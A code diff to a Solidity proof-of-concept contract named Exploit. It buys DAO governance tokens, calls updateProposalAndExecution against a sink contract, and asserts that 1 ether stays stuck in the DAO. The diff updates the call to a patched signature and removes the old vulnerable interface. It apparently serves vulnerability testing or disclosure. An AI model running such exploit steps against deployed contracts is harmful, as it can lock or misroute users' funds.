@@ -71,17 +71,10 @@ contract Exploit {
     function run() external {
         factory._buyGovernanceTokenERC20DAO{value: 1 ether}(1 ether); // STORY: buy
         bytes memory data = abi.encodeWithSelector(Sink.take.selector);
-        IERC20DAOVuln(address(dao)).updateProposalAndExecution(address(sink), data); // STORY: execute
+        dao.updateProposalAndExecution(address(sink), data, 1 ether); // STORY: execute
         forwarded = sink.received();
         stillThere = address(dao).balance; // STORY: stuck balance
         require(forwarded == 0, "value moved");
         require(stillThere == 1 ether, "not stuck"); // STORY: harm
     }
-}
-
-// The pre-fix entry point. The exploit keeps sending the same calldata (same
-// selector and arguments) as in the vulnerable run; the patched ERC20DAO no
-// longer exposes it.
-interface IERC20DAOVuln {
-    function updateProposalAndExecution(address _contract, bytes memory _data) external;
 }
